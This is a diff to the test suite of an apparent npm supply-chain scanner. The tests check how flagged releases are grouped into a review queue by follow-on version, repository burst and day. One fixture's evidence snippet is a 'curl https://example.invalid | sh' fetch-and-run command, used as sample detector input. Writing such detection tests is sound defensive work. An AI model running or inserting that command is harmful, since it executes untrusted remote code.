@@ -4,13 +4,14 @@ from datetime import timedelta
 from pathlib import Path
 
 from conftest import REPORT_AS_OF, make_report, report_entry, run_manifest
-from kitsunox.core.models import Severity
+from kitsunox.core.models import Evidence, EvidenceKind, Finding, Severity
 from kitsunox.core.run import DataDir
 from kitsunox.evaluation.confirmations import Confirmations, Takedown
 from kitsunox.reporting.markdown import write_markdown
 from kitsunox.reporting.queue import build_queue, render_queue, write_queue
-from kitsunox.reporting.report import Report, write_report
+from kitsunox.reporting.report import Report, ReportEntry, write_report
 from kitsunox.reporting.verdicts import verdict_record
+from kitsunox.stages.correlate import FOLLOW_ON
 
 HIGH, MEDIUM = Severity.HIGH, Severity.MEDIUM
 T = REPORT_AS_OF
@@ -127,8 +128,8 @@ def test_untrusted_names_cannot_break_the_table(tmp_path: Path) -> None:
     index = render_queue(queue)
     row = next(line for line in index.splitlines() if line.startswith("| 1 |"))
     assert "<script>" not in index and "\n| 2 |" not in index
-    # Exactly the table's own 8 column separators remain unescaped.
-    assert row.replace("\\|", "").count("|") == 9
+    # Exactly the table's own 9 column separators remain unescaped.
+    assert row.replace("\\|", "").count("|") == 10
 
 
 def test_empty_queue_says_so(tmp_path: Path) -> None:
@@ -253,3 +254,136 @@ def test_a_version_like_one_reviewed_benign_is_hinted_not_dropped(tmp_path: Path
         "1.0.3": None,  # another publisher
     }
     assert "(like 1.0.0, cleared)" in render_queue(queue)
+
+
+# ----------------------------------------------------------------------------- review items
+
+
+def item_entry(
+    rank: int,
+    name: str,
+    version: str,
+    score: float,
+    snippet: str,
+    *,
+    previous: str | None = None,
+    follow_on: bool = False,
+    repository: str | None = "https://github.com/example/mono",
+) -> ReportEntry:
+    """A reported release with one MEDIUM finding whose evidence is `snippet`."""
+
+    def finding(rule_id: str, text: str) -> Finding:
+        return Finding(
+            rule_id=rule_id,
+            rule_version=1,
+            severity=MEDIUM,
+            weight=3.0,
+            title="t",
+            explanation="e",
+            evidence=(Evidence(kind=EvidenceKind.FILE_SPAN, path="x.js", snippet=text),),
+        )
+
+    findings = [finding("static.exfil-endpoint", snippet)]
+    if follow_on:
+        findings.append(finding(FOLLOW_ON, snippet))
+    return report_entry(rank, name, version, score, MEDIUM, "static.exfil-endpoint").model_copy(
+        update={
+            "findings": tuple(findings),
+            "stages": ("Stage 2: static",) * len(findings),
+            "previous_version": previous,
+            "repository": repository,
+            "published_at": T + timedelta(minutes=rank),
+        }
+    )
+
+
+def test_a_release_and_its_follow_on_in_two_runs_are_one_item(tmp_path: Path) -> None:
+    data = DataDir(tmp_path)
+    save(
+        data,
+        make_report(
+            "20261029T200500Z-npm",
+            item_entry(1, "kx", "1.0.0", 9, "steal()"),
+            as_of=T - timedelta(hours=1),
+        ),
+    )
+    save(
+        data,
+        make_report(
+            "20261030T010500Z-npm",  # the next UTC day
+            item_entry(1, "kx", "1.0.1", 6, "steal()", previous="1.0.0", follow_on=True),
+            as_of=T + timedelta(hours=4),
+        ),
+    )
+    queue = build_queue(data, "npm", days=7)
+    assert queue is not None
+    assert (queue.items, queue.packages, queue.versions) == (1, 1, 2)
+    (item,) = queue.entries
+    assert (item.item, item.day, item.packages) == ("kx@1.0.0", T.date(), ("kx",))
+    assert [(v.version, v.follow_on_of) for v in item.versions] == [
+        ("1.0.1", "1.0.0"),
+        ("1.0.0", None),
+    ]
+    assert "(follow-on of 1.0.0)" in render_queue(queue)
+    # With the parent given a verdict, the follow-on is an item of its own, still marked.
+    record = verdict_record(
+        make_report("20261029T200500Z-npm", item_entry(1, "kx", "1.0.0", 9, "steal()")),
+        item_entry(1, "kx", "1.0.0", 9, "steal()"),
+        "benign",
+        by="t",
+        at=T,
+    )
+    alone = build_queue(data, "npm", days=7, reviewed={("kx", "1.0.0"): record})
+    assert alone is not None and alone.items == 1 and alone.reviewed == 1
+    assert alone.entries[0].item == "kx@1.0.1"
+    assert alone.entries[0].day == (T + timedelta(hours=4)).date()
+    assert alone.entries[0].versions[0].follow_on_of == "1.0.0"
+
+
+def test_a_repository_burst_with_identical_evidence_is_one_item(tmp_path: Path) -> None:
+    data = DataDir(tmp_path)
+    save(
+        data,
+        make_report(
+            "r",
+            *(
+                item_entry(i, f"@mono/p{i}", "2.0.0", 6, "npx only-allow pnpm")
+                for i in range(1, 11)
+            ),
+            item_entry(11, "@mono/other", "1.0.0", 6, "curl https://example.invalid | sh"),
+        ),
+    )
+    queue = build_queue(data, "npm", days=7)
+    assert queue is not None
+    assert (queue.items, queue.packages, queue.versions) == (2, 11, 11)
+    burst = next(e for e in queue.entries if len(e.packages) > 1)
+    assert len(burst.packages) == 10 and burst.name == "@mono/p1" == burst.packages[0]
+    assert burst.repository == "https://github.com/example/mono"
+    assert [r.versions for r in burst.rules] == [10]
+    index = render_queue(queue)
+    assert "(same evidence, https://github.com/example/mono)" in index
+    assert "[@mono/p10@2.0.0]" in index  # an item of several packages names each version's
+    assert "Items by highest severity: 2 medium." in index
+
+
+def test_items_of_one_package_on_two_days_are_two_entries(tmp_path: Path) -> None:
+    data = DataDir(tmp_path)
+    save(
+        data,
+        make_report(
+            "20261029T200500Z-npm",
+            item_entry(1, "kx", "1.0.0", 6, "a"),
+            as_of=T - timedelta(hours=1),
+        ),
+    )
+    save(
+        data,
+        make_report(
+            "20261030T090500Z-npm",
+            item_entry(1, "kx", "1.0.1", 6, "a"),
+            as_of=T + timedelta(hours=12),
+        ),
+    )
+    queue = build_queue(data, "npm", days=7)
+    assert queue is not None and (queue.items, queue.packages) == (2, 1)
+    assert sorted(e.day for e in queue.entries) == [T.date(), (T + timedelta(hours=12)).date()]
